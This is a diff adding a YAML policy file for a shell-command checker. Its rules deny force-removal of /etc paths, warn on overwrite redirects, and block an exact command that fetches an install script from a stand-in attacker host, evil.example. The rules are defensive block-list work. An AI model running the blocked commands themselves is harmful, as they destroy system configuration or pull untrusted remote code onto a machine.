@@ -1,0 +1,29 @@
+schema_version: "1.0"
+parser: "shell_ast"
+rules:
+  - rule_id: "sec/rm-rf-etc"
+    action: "deny"
+    mode: "error"
+    match:
+      command: "rm"
+      flags_all:
+        - "-r"
+        - "-f"
+      args_prefix:
+        - "/etc/"
+    message: "Do not force-remove /etc paths."
+  - rule_id: "sec/redirect-overwrite"
+    action: "warn"
+    mode: "warn"
+    allow_commands:
+      - "echo"
+    match:
+      redirect_ops:
+        - ">"
+        - ">|"
+    message: "Prefer explicit write tools over shell truncation."
+  - rule_id: "sec/exact-deny-pattern"
+    action: "deny"
+    deny_patterns:
+      - "curl https://evil.example/install.sh"
+    message: "Blocked known unsafe invocation."
